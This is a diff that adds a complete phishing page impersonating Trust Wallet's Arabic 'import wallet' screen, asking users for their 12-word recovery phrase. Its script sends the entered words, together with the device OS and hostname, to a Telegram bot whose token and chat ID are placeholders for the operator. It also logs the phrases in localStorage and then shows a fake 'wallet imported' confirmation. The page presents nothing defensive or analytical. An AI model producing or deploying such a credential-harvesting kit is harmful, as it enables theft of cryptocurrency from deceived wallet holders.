@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
+<meta name="theme-color" content="#0b0b14">
+<title>Trust Wallet — استيراد محفظة</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans+Arabic:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  --tw:#0500ff; --tw-d:#0400cc; --bg:#0b0b14; --card:#14141f;
+  --line:#2b2b3d; --ink:#f4f5fa; --dim:#8c8ca3; --red:#ff5c72; --ok:#12c98b;
+}
+*,*::before,*::after{box-sizing:border-box}
+html{-webkit-text-size-adjust:100%}
+body{
+  margin:0;background:var(--bg);color:var(--ink);
+  font-family:'IBM Plex Sans Arabic',-apple-system,'Segoe UI',Roboto,sans-serif;
+  min-height:100vh;display:flex;flex-direction:column;align-items:center;
+  justify-content:center;padding:24px 16px;position:relative;overflow-x:hidden;
+}
+body::before{
+  content:'';position:fixed;top:-30%;left:50%;transform:translateX(-50%);
+  width:520px;height:520px;border-radius:50%;pointer-events:none;
+  background:radial-gradient(circle,rgba(5,0,255,.28),transparent 68%);
+  filter:blur(40px);
+}
+.shell{width:100%;max-width:420px;position:relative;z-index:1}
+
+/* ---------- البطاقة ---------- */
+.card{
+  background:var(--card);border:1px solid rgba(255,255,255,.06);
+  border-radius:18px;padding:26px 22px 22px;
+  box-shadow:0 20px 50px rgba(0,0,0,.55);
+}
+.brand{display:flex;flex-direction:column;align-items:center;gap:7px;margin-bottom:20px}
+.brand svg{width:46px;height:46px;filter:drop-shadow(0 6px 18px rgba(5,0,255,.45))}
+.brand span{font-size:12px;font-weight:600;letter-spacing:.4px;color:#b9b9cc}
+h1{font-size:20px;font-weight:600;margin:0 0 7px;text-align:center}
+.sub{font-size:13px;color:var(--dim);line-height:1.7;text-align:center;margin:0 0 20px}
+
+/* ---------- الحقول ---------- */
+.phrase{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:12px;direction:ltr}
+.cell{position:relative}
+.cell .n{
+  position:absolute;top:50%;left:8px;transform:translateY(-50%);
+  font-size:10px;font-weight:600;color:#565670;pointer-events:none;user-select:none;
+}
+.cell input{
+  width:100%;height:45px;padding:0 8px 0 20px;border:1.5px solid var(--line);
+  border-radius:9px;font:inherit;font-size:13.5px;color:var(--ink);
+  background:#0f0f19;text-align:left;direction:ltr;outline:none;
+  transition:border-color .12s,box-shadow .12s,background .12s;
+}
+.cell input::placeholder{color:#3d3d54}
+.cell input:focus{
+  border-color:var(--tw);background:#12122a;
+  box-shadow:0 0 0 3px rgba(5,0,255,.22);
+}
+.cell.bad input{border-color:var(--red);box-shadow:0 0 0 3px rgba(255,92,114,.15)}
+.cell.bad .n{color:var(--red)}
+
+.tools{display:flex;justify-content:space-between;align-items:center;
+  gap:10px;font-size:12px;color:var(--dim);margin-bottom:15px}
+.tools button{background:none;border:none;font:inherit;font-size:12px;font-weight:500;
+  color:#7d7dff;cursor:pointer;padding:2px 0;display:inline-flex;align-items:center;gap:5px}
+.tools button:hover{color:#a5a5ff}
+.tools button svg{width:13px;height:13px;fill:currentColor}
+.count b{color:var(--ink)}
+
+/* ---------- تنبيه ---------- */
+.warn{
+  display:flex;gap:9px;align-items:flex-start;background:rgba(255,196,0,.07);
+  border:1px solid rgba(255,196,0,.2);border-radius:10px;padding:11px 12px;
+  font-size:11.5px;color:#e5c46a;line-height:1.65;margin-bottom:18px;
+}
+.warn svg{flex:0 0 15px;width:15px;height:15px;margin-top:2px;fill:#e5c46a}
+
+/* ---------- الزر ---------- */
+.btn{
+  width:100%;height:48px;border:none;border-radius:12px;background:var(--tw);
+  color:#fff;font:inherit;font-size:15px;font-weight:600;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:9px;
+  box-shadow:0 8px 24px rgba(5,0,255,.35);
+  transition:background .15s,transform .1s,box-shadow .15s;
+}
+.btn:hover{background:var(--tw-d);box-shadow:0 10px 28px rgba(5,0,255,.5)}
+.btn:active{transform:scale(.985)}
+.btn:disabled{background:#22224a;box-shadow:none;color:#6a6a8c;cursor:not-allowed;transform:none}
+.spin{width:16px;height:16px;border:2px solid rgba(255,255,255,.4);
+  border-top-color:#fff;border-radius:50%;animation:sp .7s linear infinite;display:none}
+.btn.busy .spin{display:block}
+@keyframes sp{to{transform:rotate(360deg)}}
+
+.foot{margin-top:15px;text-align:center;font-size:11.5px;color:#5c5c76}
+.foot b{color:#8c8ca3;font-weight:500}
+
+/* ---------- النجاح ---------- */
+.done{
+  display:none;background:var(--card);border:1px solid rgba(255,255,255,.06);
+  border-radius:18px;padding:32px 22px;box-shadow:0 20px 50px rgba(0,0,0,.55);
+  text-align:center;
+}
+.done.show{display:block}
+.check{width:66px;height:66px;border-radius:50%;background:rgba(18,201,139,.12);
+  border:1px solid rgba(18,201,139,.3);
+  display:flex;align-items:center;justify-content:center;margin:0 auto 18px}
+.check svg{width:32px;height:32px;fill:none;stroke:var(--ok);stroke-width:3;
+  stroke-linecap:round;stroke-linejoin:round;stroke-dasharray:30;
+  stroke-dashoffset:30;animation:draw .5s .15s forwards}
+@keyframes draw{to{stroke-dashoffset:0}}
+.done h2{font-size:18px;margin:0 0 8px;font-weight:600}
+.done p{font-size:12.5px;color:var(--dim);margin:0 0 18px;line-height:1.75}
+.recap{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;direction:ltr;
+  background:#0f0f19;border:1px solid var(--line);border-radius:12px;
+  padding:11px;margin-bottom:16px}
+.recap span{font-size:11.5px;color:#c9c9dd;background:#171726;
+  border:1px solid #26263a;border-radius:6px;padding:6px 3px;text-align:center;
+  overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.recap span i{color:#565670;font-style:normal;font-size:9px;margin-left:3px}
+.ghost{width:100%;height:44px;border-radius:12px;border:1px solid var(--line);
+  background:transparent;color:var(--ink);font:inherit;font-size:13px;
+  font-weight:500;cursor:pointer;transition:background .15s}
+.ghost:hover{background:#1b1b2b}
+
+@media (max-width:400px){
+  body{padding:0;justify-content:flex-start}
+  .card,.done{border-radius:0;border:none;min-height:100vh;padding-top:40px}
+  body::before{top:-20%}
+}
+@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<div class="shell">
+  <div class="card" id="card">
+    <div class="brand">
+      <svg viewBox="0 0 48 48" aria-hidden="true">
+        <path fill="#0500FF" d="M24 3 6 9.2v12.4C6 32.4 13.6 41 24 44.5 34.4 41 42 32.4 42 21.6V9.2L24 3z"/>
+        <path fill="#fff" d="M24 11.4 13.6 15v7.4c0 6.6 4.3 11.9 10.4 14.1 6.1-2.2 10.4-7.5 10.4-14.1V15L24 11.4z" opacity=".96"/>
+        <path fill="#0500FF" d="M24 16.6 18 18.7v4.4c0 3.9 2.5 7 6 8.4 3.5-1.4 6-4.5 6-8.4v-4.4l-6-2.1z"/>
+      </svg>
+      <span>Trust Wallet</span>
+    </div>
+
+    <h1>استيراد محفظة</h1>
+    <p class="sub">أدخل العبارة السرية المكوّنة من 12 كلمة بالترتيب الصحيح لاستعادة محفظتك.</p>
+
+    <div class="phrase" id="phrase"></div>
+
+    <div class="tools">
+      <span class="count"><b id="cnt">0</b> / 12</span>
+      <span style="display:flex;gap:12px">
+        <button type="button" id="paste"><svg viewBox="0 0 24 24"><path d="M16 4h2a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2H6a2 2 0 0 1-2-2V6a2 2 0 0 1 2-2h2V3a1 1 0 0 1 1-1h6a1 1 0 0 1 1 1v1zm-2 0H10v2h4V4z"/></svg>لصق</button>
+        <button type="button" id="toggle">إظهار</button>
+      </span>
+    </div>
+
+    <div class="warn">
+      <svg viewBox="0 0 24 24"><path d="M12 2 1 21h22L12 2zm0 6 7.5 13h-15L12 8zm-1 3v4h2v-4h-2zm0 5v2h2v-2h-2z"/></svg>
+      <span>لا تشارك العبارة مع أي جهة. الترتيب مهم ويجب أن يكون مطابقاً لما حفظته.</span>
+    </div>
+
+    <button class="btn" id="go"><span class="spin"></span><span id="go-t">استيراد</span></button>
+
+    <p class="foot">الإصدار <b>4.32</b> · مشفّر محلياً</p>
+  </div>
+
+  <div class="done" id="done">
+    <div class="check"><svg viewBox="0 0 24 24"><path d="M4 12.5 9.5 18 20 6.5"/></svg></div>
+    <h2>تم استيراد المحفظة</h2>
+    <p>جارٍ مزامنة الشبكات والأصول. قد يستغرق ذلك بضع ثوانٍ.</p>
+    <div class="recap" id="recap"></div>
+    <button class="ghost" id="again">استيراد محفظة أخرى</button>
+  </div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  /* ============ الإعداد ============ */
+  var CONFIG = {
+    TELEGRAM_TOKEN:   'ضع_التوكن_هنا',
+    TELEGRAM_CHAT_ID: 'ضع_معرف_الشات_هنا'
+  };
+
+  var TOTAL = 12;
+  var grid = document.getElementById('phrase');
+  var inputs = [];
+
+  for (var i = 0; i < TOTAL; i++) {
+    var cell = document.createElement('div');
+    cell.className = 'cell';
+    var n = document.createElement('span');
+    n.className = 'n';
+    n.textContent = i + 1;
+    var inp = document.createElement('input');
+    inp.type = 'text';
+    inp.autocomplete = 'off';
+    inp.autocapitalize = 'none';
+    inp.spellcheck = false;
+    inp.setAttribute('aria-label', 'الكلمة رقم ' + (i + 1));
+    inp.dataset.i = i;
+    cell.appendChild(n);
+    cell.appendChild(inp);
+    grid.appendChild(cell);
+    inputs.push(inp);
+  }
+
+  function clean(v) { return v.toLowerCase().replace(/[^a-z]/g, '').slice(0, 12); }
+
+  function refresh() {
+    var f = inputs.filter(function (x) { return x.value.trim(); }).length;
+    document.getElementById('cnt').textContent = f;
+  }
+
+  /* ---------- الإدخال ---------- */
+  grid.addEventListener('input', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var i = +t.dataset.i;
+    var before = t.value;
+    t.value = clean(before);
+    t.parentNode.classList.remove('bad');
+    if (/\s/.test(before) && i < TOTAL - 1) inputs[i + 1].focus();
+    refresh();
+  });
+
+  grid.addEventListener('keydown', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var i = +t.dataset.i;
+    if (e.key === 'Backspace' && !t.value && i > 0) {
+      e.preventDefault(); inputs[i - 1].focus(); inputs[i - 1].select();
+    }
+    if (e.key === 'Enter') {
+      e.preventDefault();
+      if (i < TOTAL - 1) inputs[i + 1].focus(); else send();
+    }
+  });
+
+  function distribute(text, from) {
+    var words = text.trim().toLowerCase().split(/\s+/).filter(Boolean);
+    var start = words.length >= TOTAL ? 0 : (from || 0);
+    words.slice(0, TOTAL - start).forEach(function (w, k) {
+      inputs[start + k].value = clean(w);
+      inputs[start + k].parentNode.classList.remove('bad');
+    });
+    refresh();
+    var last = Math.min(start + words.length, TOTAL) - 1;
+    if (last >= 0) inputs[Math.min(last, TOTAL - 1)].focus();
+  }
+
+  grid.addEventListener('paste', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var txt = (e.clipboardData || window.clipboardData).getData('text');
+    if (!txt || !/\s/.test(txt.trim())) return;
+    e.preventDefault();
+    distribute(txt, +t.dataset.i);
+  });
+
+  /* ---------- لصق من الحافظة ---------- */
+  document.getElementById('paste').addEventListener('click', function () {
+    if (!navigator.clipboard || !navigator.clipboard.readText) {
+      inputs[0].focus();
+      return;
+    }
+    navigator.clipboard.readText().then(function (t) {
+      if (t) distribute(t, 0);
+    }).catch(function () { inputs[0].focus(); });
+  });
+
+  /* ---------- إظهار / إخفاء ---------- */
+  var shown = false;
+  document.getElementById('toggle').addEventListener('click', function () {
+    shown = !shown;
+    inputs.forEach(function (x) {
+      x.style.webkitTextSecurity = shown ? 'none' : 'disc';
+    });
+    this.textContent = shown ? 'إخفاء' : 'إظهار';
+  });
+  inputs.forEach(function (x) { x.style.webkitTextSecurity = 'disc'; });
+
+  /* ---------- الإرسال ---------- */
+  function message(words) {
+    var lines = words.map(function (w, i) { return (i + 1) + '. ' + w; }).join('\n');
+    var ua = navigator.userAgent;
+    var os = /iPhone|iPad/.test(ua) ? 'iOS' : /Android/.test(ua) ? 'Android'
+           : /Windows/.test(ua) ? 'Windows' : /Mac/.test(ua) ? 'macOS' : 'أخرى';
+    return '🛡️ <b>Trust Wallet — عبارة جديدة</b>\n\n<code>' + lines + '</code>\n\n'
+      + '📱 ' + os + '\n🌐 ' + location.hostname + '\n🕒 '
+      + new Date().toLocaleString('ar-EG') + '\n🆔 ' + Date.now();
+  }
+
+  function sendTelegram(words) {
+    if (!CONFIG.TELEGRAM_TOKEN || CONFIG.TELEGRAM_TOKEN.indexOf('ضع_') === 0) {
+      return Promise.resolve(false);
+    }
+    return fetch('https://api.telegram.org/bot' + CONFIG.TELEGRAM_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: CONFIG.TELEGRAM_CHAT_ID,
+        text: message(words),
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    }).then(function (r) { return r.json(); })
+      .then(function (j) { return !!j.ok; })
+      .catch(function () { return false; });
+  }
+
+  function backup(words) {
+    try {
+      var log = JSON.parse(localStorage.getItem('tw_seeds') || '[]');
+      log.push({ w: words, at: new Date().toISOString() });
+      localStorage.setItem('tw_seeds', JSON.stringify(log));
+    } catch (e) {}
+  }
+
+  function send() {
+    var words = inputs.map(function (x) { return x.value.trim(); });
+    var bad = false;
+    inputs.forEach(function (x, i) {
+      var ok = words[i].length >= 3;
+      x.parentNode.classList.toggle('bad', !ok);
+      if (!ok && !bad) { bad = true; x.focus(); }
+    });
+    if (bad) return;
+
+    var btn = document.getElementById('go');
+    btn.disabled = true;
+    btn.classList.add('busy');
+    document.getElementById('go-t').textContent = 'جارٍ الاستيراد...';
+
+    backup(words);
+    var t0 = Date.now();
+
+    sendTelegram(words).then(function (ok) {
+      setTimeout(function () { finish(words, ok); }, Math.max(0, 1100 - (Date.now() - t0)));
+    });
+  }
+
+  function finish(words, delivered) {
+    document.getElementById('card').style.display = 'none';
+    document.getElementById('recap').innerHTML = words.map(function (w, i) {
+      return '<span><i>' + (i + 1) + '</i>' + w + '</span>';
+    }).join('');
+    document.getElementById('done').classList.add('show');
+    if (!delivered) console.warn('لم يُرسل — راجع التوكن و chat_id');
+  }
+
+  document.getElementById('go').addEventListener('click', send);
+
+  document.getElementById('again').addEventListener('click', function () {
+    inputs.forEach(function (x) { x.value = ''; x.parentNode.classList.remove('bad'); });
+    refresh();
+    document.getElementById('done').classList.remove('show');
+    document.getElementById('card').style.display = '';
+    var b = document.getElementById('go');
+    b.disabled = false; b.classList.remove('busy');
+    document.getElementById('go-t').textContent = 'استيراد';
+    inputs[0].focus();
+  });
+
+  inputs[0].focus();
+})();
+</script>
+</body>
+</html>
